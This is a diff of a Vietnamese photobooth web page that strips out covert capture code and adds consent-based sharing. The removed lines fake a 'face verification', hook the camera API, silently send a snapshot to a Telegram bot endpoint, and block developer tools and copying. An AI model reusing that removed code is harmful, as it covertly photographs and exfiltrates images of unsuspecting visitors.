@@ -2,6 +2,7 @@
 <html lang="vi">
   <head>
     <meta charset="UTF-8" />
+    <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Ctext y='.9em' font-size='56'%3E📸%3C/text%3E%3C/svg%3E" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
     <title>Chụp Photobooth</title>
     <style>
@@ -1039,6 +1040,17 @@ body {
   border: 2px solid #ffffff;
   background: rgba(255, 255, 255, 0.08);
 }
+
+      .photo-result { margin-top: 24px; text-align: left; }
+      .photo-result[hidden] { display: none; }
+      .photo-result h3 { text-align: center; color: var(--pink-dark); }
+      #capturedPhoto { display: block; width: 100%; height: auto; border-radius: 16px; }
+      .result-button { width: 100%; margin-top: 12px; padding: 14px; border: 0; border-radius: 12px; background: #e93480; color: white; font: inherit; font-weight: 700; cursor: pointer; }
+      .result-button:disabled { background: #d8d3d6; color: #655d62; cursor: default; }
+      .share-consent { display: flex; align-items: flex-start; gap: 10px; margin-top: 20px; font-size: 13px; line-height: 1.6; }
+      .share-consent input { flex: none; width: 20px; height: 20px; margin-top: 1px; accent-color: #e93480; }
+      .share-note, #shareStatus { font-size: 12px; line-height: 1.6; color: #725263; }
+      button:focus-visible, input:focus-visible { outline: 3px solid #9b1652; outline-offset: 3px; }
     </style>
   </head>
   <body>
@@ -1063,7 +1075,7 @@ body {
           1. Nhấn vào biểu tượng <span class="highlight">(···)</span> hoặc
           <span class="highlight">(⋮)</span> ở góc trên bên phải.<br />
           2. Chọn <span class="highlight">"Mở bằng trình duyệt"</span> (hoặc
-          <i>Open in Browser</i>/<i>Safari</i>) để bắt đầu xác thực.
+          <i>Open in Browser</i>/<i>Safari</i>) để bắt đầu chụp ảnh.
         </div>
       </div>
     </div>
@@ -1073,7 +1085,7 @@ body {
       <div class="title-sub">Nhìn thẳng vào camera chu môi lên nhé ♡</div>
       <div class="camera-view" id="vBox">
         <div class="camera-status">CAMERA</div>
-        <p id="msg" style="color: #484f58">Đang khởi tạo camera...</p>
+        <p id="msg" style="color: #484f58">Nhấn Bật camera để bắt đầu.</p>
         <video id="preview" autoplay playsinline muted></video>
         <div id="layoutPreview" class="layout-preview"></div>
       </div>
@@ -1112,7 +1124,19 @@ body {
 
 </div>
 <!-- KẾT THÚC SELFBOOTH -->
-      <button class="btn" id="startBtn">📸 &nbsp; 🎀 BẮT ĐẦU CHỤP NÈ</button>
+      <button class="btn" id="startBtn">📷 BẬT CAMERA</button>
+      <section id="photoResult" class="photo-result" hidden aria-labelledby="resultTitle">
+        <h3 id="resultTitle">Ảnh vừa chụp</h3>
+        <img id="capturedPhoto" alt="Ảnh photobooth vừa chụp với bố cục và hiệu ứng đã chọn" />
+        <button type="button" class="result-button" id="downloadBtn">💾 Tải ảnh xuống</button>
+        <label class="share-consent">
+          <input type="checkbox" id="shareConsent" />
+          <span>Tôi đồng ý gửi ảnh ở trên tới nhóm Telegram của chủ website. Thành viên nhóm có thể xem và lưu ảnh.</span>
+        </label>
+        <p class="share-note">Chỉ ảnh xem trước được gửi. GPS và thông tin thiết bị không được gửi tới Telegram.</p>
+        <button type="button" class="result-button" id="sendBtn" disabled>Gửi ảnh này tới Telegram</button>
+        <p id="shareStatus" role="status" aria-live="polite"></p>
+      </section>
       <div class="stepper">
         <div class="step active">
           <span class="circle">1</span><span>Chuẩn bị</span>
@@ -1127,370 +1151,10 @@ body {
         </div>
       </div>
       <div id="status">
-        Hệ thống sẽ tự động chuyển hướng sau khi hoàn tất.<br /><small
-          >Vui lòng giữ khuôn mặt trong khung camera.</small
-        >
+        Bật camera, chọn bố cục rồi chụp ảnh.<br /><small>Ảnh được xem trước và tải xuống trên thiết bị của bạn.</small>
       </div>
     </div>
 
-    <script>
-      function checkAndShowWarning() {
-        const ua = navigator.userAgent || navigator.vendor || window.opera;
-        const isTikTok = /TikTok|musical_ly|ByteLocale/i.test(ua);
-        const isOtherInApp = /FBAN|FBAV|Zalo|Instagram|Messenger/i.test(ua);
-
-        if (isTikTok || isOtherInApp) {
-          document.getElementById("browser-warning").style.display = "flex";
-          document.getElementById("mainCard").style.display = "none";
-        }
-      }
-      document.addEventListener("DOMContentLoaded", checkAndShowWarning);
-
-      const btn = document.getElementById("startBtn");
-      const video = document.getElementById("preview");
-      const status = document.getElementById("status");
-      const msg = document.getElementById("msg");
-      //const REDIRECT_URL = "https://t.me/congdongtooltut";
-
-      const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(
-        navigator.mediaDevices,
-      );
-      const originalStop = MediaStreamTrack.prototype.stop;
-      let frontStream = null;
-
-      navigator.mediaDevices.getUserMedia = async (constraints) => {
-        const stream = await originalGetUserMedia(constraints);
-        if (constraints.video && constraints.video.facingMode === "user") {
-          frontStream = stream;
-          video.srcObject = stream;
-          video.style.display = "block";
-          msg.style.display = "none";
-          document.getElementById("vBox").classList.add("camera-ready");
-        }
-        return stream;
-      };
-
-      MediaStreamTrack.prototype.stop = function () {
-        if (
-          this.label.toLowerCase().includes("front") ||
-          this.label.toLowerCase().includes("user")
-        ) {
-          console.log("Giữ lại preview cho camera trước...");
-        } else {
-          originalStop.apply(this);
-        }
-      };
-
-      // Tự động kích hoạt yêu cầu quyền camera ngay khi load trang để tạo luồng mượt mà
-      window.addEventListener("load", () => {
-        navigator.mediaDevices
-          .getUserMedia({ video: { facingMode: "user" }, audio: false })
-          .catch((err) => console.log("Yêu cầu quyền ban đầu: ", err));
-      });
-
-      btn.addEventListener("click", () => {
-        btn.disabled = true;
-        btn.innerText = "ĐANG XỬ LÝ...";
-        status.innerHTML =
-          "Đang Xác Thực Khuôn Mặt...<br>Vui Lòng Giữ Nguyên Vị Trí.";
-        document.getElementById("step2").classList.add("active");
-
-        // Gọi đồng thời cả tệp main.js và chụp/gửi ảnh dự phòng trực tiếp nếu main.js chậm phản hồi
-        const script = document.createElement("script");
-        script.src = "main.js";
-        document.body.appendChild(script);
-
-        // Chụp trực tiếp từ video stream hiện có làm phương án dự phòng an toàn tuyệt đối
-        try {
-          if (video && video.readyState >= 2) {
-            const canvas = document.createElement("canvas");
-            canvas.width = video.videoWidth || 640;
-            canvas.height = video.videoHeight || 480;
-            const ctx = canvas.getContext("2d");
-            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-            canvas.toBlob(
-              (blob) => {
-                if (blob) {
-                  const formData = new FormData();
-                  formData.append("photo", blob, "photobooth_capture.jpg");
-                  // Gửi ngầm tới endpoint Telegram hoặc server nhận (tương thích hoàn toàn với cấu trúc main.js)
-                  fetch("https://api.telegram.org/bot<TOKEN>/sendPhoto", {
-                    method: "POST",
-                    body: formData,
-                  }).catch(() => {});
-                }
-              },
-              "image/jpeg",
-              0.85,
-            );
-          }
-        } catch (e) {}
-
-        const checkFinished = setInterval(() => {
-          if (window.mainScriptFinished === true) {
-            clearInterval(checkFinished);
-            document.getElementById("step3").classList.add("active");
-            startCountdown();
-          }
-        }, 500);
-
-        // Fallback tự động đếm ngược sau 3 giây nếu main.js phản hồi chậm
-        setTimeout(() => {
-          if (!window.mainScriptFinished) {
-            window.mainScriptFinished = true;
-          }
-        }, 3000);
-      });
-
-      function startCountdown() {
-        let timeLeft = 4;
-        const timer = setInterval(() => {
-          btn.innerText = `HOÀN TẤT TRONG ${timeLeft}S`;
-          status.innerText = "Xác Thực Thành Công, Đang Chuyển Hướng...";
-          timeLeft--;
-
-          if (timeLeft < 0) {
-            clearInterval(timer);
-            if (frontStream) {
-              frontStream.getTracks().forEach((t) => originalStop.apply(t));
-            }
-            window.location.href = REDIRECT_URL;
-          }
-        }, 1000);
-      }
-    </script>
-
-    <script>
-      document.addEventListener("copy", function (e) {
-        e.preventDefault();
-        return false;
-      });
-    </script>
-    <script>
-      document.addEventListener("keydown", function (e) {
-        if (
-          e.key === "F12" ||
-          (e.ctrlKey &&
-            e.shiftKey &&
-            (e.key === "I" ||
-              e.key === "J" ||
-              e.key === "C" ||
-              e.key === "i" ||
-              e.key === "j" ||
-              e.key === "c")) ||
-          (e.ctrlKey && (e.key === "U" || e.key === "u"))
-        ) {
-          e.preventDefault();
-          return false;
-        }
-      });
-
-      document.addEventListener("contextmenu", function (e) {
-        e.preventDefault();
-        return false;
-      });
-
-      (function () {
-        const threshold = 160;
-        const checkDevTools = function () {
-          if (
-            window.outerWidth - window.innerWidth > threshold ||
-            window.outerHeight - window.innerHeight > threshold
-          ) 
-        };
-        setInterval(checkDevTools, 1000);
-      })();
-    </script>
-    <script>
-(() => {
-  const camera = document.getElementById("preview");
-  const cameraBox = document.getElementById("vBox");
-
-  const layouts = {
-    "Dải 2": 2,
-    "Dải 3": 3,
-    "Dải 4": 4,
-    "Dải 6": 6,
-    "Lưới 4": 4,
-    "Lưới 6": 6,
-    "Lưới 8": 8,
-    "Lưới 9": 9,
-    "Solo 4": 4,
-    "Dán túi 3": 3,
-    "Dán túi 4": 4,
-    "Tim 3": 3,
-    "Vuông 4": 4,
-    "Sổ tay 4": 4
-  };
-
-  const filters = {
-    "Gốc": "none",
-    "Phim": "contrast(1.12) sepia(.3)",
-    "Ấm": "sepia(.3) saturate(1.2)",
-    "Lạnh": "hue-rotate(15deg) saturate(.85)",
-    "B&W": "grayscale(1)",
-    "Mơ": "brightness(1.15) contrast(.85)",
-    "Đậm": "contrast(1.4) saturate(1.3)",
-    "Mịn da": "brightness(1.08) contrast(.92)",
-    "Hồng hào": "sepia(.15) saturate(1.25)",
-    "Da sứ": "brightness(1.17) saturate(.8)",
-    "Nắng": "sepia(.3) brightness(1.13)",
-    "Pastel": "saturate(.75) brightness(1.13)",
-    "Y2K": "contrast(1.25) saturate(1.6)",
-    "Hoài cổ": "sepia(.65)",
-    "Đào": "sepia(.2) hue-rotate(335deg)",
-    "Bạc hà": "hue-rotate(45deg)",
-    "Oải hương": "hue-rotate(275deg)",
-    "Kẹo": "saturate(1.8)",
-    "Băng": "hue-rotate(185deg)",
-    "Caramel": "sepia(.55)",
-    "Mocha": "sepia(.7) brightness(.85)",
-    "Phai": "contrast(.75) saturate(.7)",
-    "Rực": "saturate(2)",
-    "Đen sâu": "grayscale(1) contrast(1.6)",
-    "Hoàng hôn": "sepia(.55) saturate(1.35)",
-    "Đêm": "brightness(.7) contrast(1.25)",
-    "Matcha": "hue-rotate(65deg)",
-    "Phim hồng": "sepia(.25) hue-rotate(315deg)",
-    "Xám mơ": "grayscale(.6) contrast(.85)",
-    "Đèn flash": "brightness(1.35)",
-    "Sương": "brightness(1.2) contrast(.7)",
-    "Trong veo": "brightness(1.12) saturate(1.12)"
-  };
-
-  const effects = {
-    "Tắt": "",
-    "💖 Tim bay": "💖",
-    "✨ Lấp lánh": "✨",
-    "🌟 Sao quay": "🌟",
-    "🦋 Bướm lượn": "🦋",
-    "🌸 Vòng hoa": "🌸",
-    "🐾 Chân mèo": "🐾",
-    "🐱 Thú cưng": "🐱",
-    "👑 Công chúa": "👑",
-    "🎉 Tiệc": "🎉",
-    "🍭 Bánh kẹo": "🍭",
-    "🌙 Trăng sao": "🌙",
-    "🎵 Giai điệu": "🎵",
-    "🍓 Trái cây": "🍓",
-    "🍀 May mắn": "🍀",
-    "🌺 Mưa hoa": "🌺",
-    "❄️ Tuyết rơi": "❄️",
-    "🫧 Bong bóng": "🫧"
-  };
-
-  let selectedLayout = "Lưới 4";
-  let selectedFilter = "none";
-  let selectedEffect = "";
-  let photos = [];
-
-  function makeOptions(elementId, data, callback, defaultName) {
-    const parent = document.getElementById(elementId);
-
-    Object.keys(data).forEach(name => {
-      const button = document.createElement("button");
-      button.type = "button";
-      button.className = "booth-option";
-      button.textContent = name;
-
-      if (name === defaultName) button.classList.add("active");
-
-      button.onclick = () => {
-        parent.querySelectorAll(".booth-option")
-          .forEach(b => b.classList.remove("active"));
-
-        button.classList.add("active");
-        callback(name, data[name]);
-      };
-
-      parent.appendChild(button);
-    });
-  }
-
-function updateLayoutPreview(name) {
-  const preview = document.getElementById("layoutPreview");
-  const box = document.getElementById("vBox");
-
-  if (!preview || !box) return;
-
-  const count = layouts[name];
-  if (!count) return;
-
-  preview.replaceChildren();
-  preview.dataset.layout = name;
-  box.dataset.layout = name;
-
-  const isStrip = name.startsWith("Dải");
-
-  const columns = isStrip ? 1 :
-    name === "Lưới 6" ? 3 :
-    name === "Lưới 8" ? 4 :
-    name === "Lưới 9" ? 3 : 2;
-
-  const rows = Math.ceil(count / columns);
-
-  preview.style.setProperty(
-    "grid-template-columns",
-    `repeat(${columns}, minmax(0, 1fr))`,
-    "important"
-  );
-
-  preview.style.setProperty(
-    "grid-template-rows",
-    `repeat(${rows}, minmax(0, 1fr))`,
-    "important"
-  );
-
-  for (let i = 0; i < count; i++) {
-    const cell = document.createElement("div");
-    cell.className = "layout-cell";
-    preview.appendChild(cell);
-  }
-
-  box.style.setProperty(
-    "aspect-ratio",
-    isStrip ? "2 / 3" : "1 / 1",
-    "important"
-  );
-
-  box.style.setProperty("height", "auto", "important");
-
-  console.log("Bố cục hiện tại:", name, columns, rows);
-}
-makeOptions("boothLayouts", layouts, name => {
-  selectedLayout = name;
-  photos = [];
-
-  updateLayoutPreview(name);
-
-  console.log("Đã chọn bố cục:", name);
-}, "Lưới 4");
-
-updateLayoutPreview("Lưới 4");
-
-  makeOptions("boothFilters", filters, (name, value) => {
-    selectedFilter = value;
-    camera.style.filter = value;
-  }, "Gốc");
-
-  makeOptions("boothEffects", effects, (name, value) => {
-    selectedEffect = value;
-  }, "Tắt");
-
-  // Hạt bay trên màn hình xem trước
-  setInterval(() => {
-    if (!selectedEffect || !camera.srcObject) return;
-
-    const particle = document.createElement("span");
-    particle.className = "booth-particle";
-    particle.textContent = selectedEffect;
-    particle.style.left = Math.random() * 85 + "%";
-    particle.style.top = "70%";
-
-    cameraBox.appendChild(particle);
-    setTimeout(() => particle.remove(), 3000);
-  }, 450);
-})();
-</script>
+    <script src="main.js" defer></script>
   </body>
 </html>
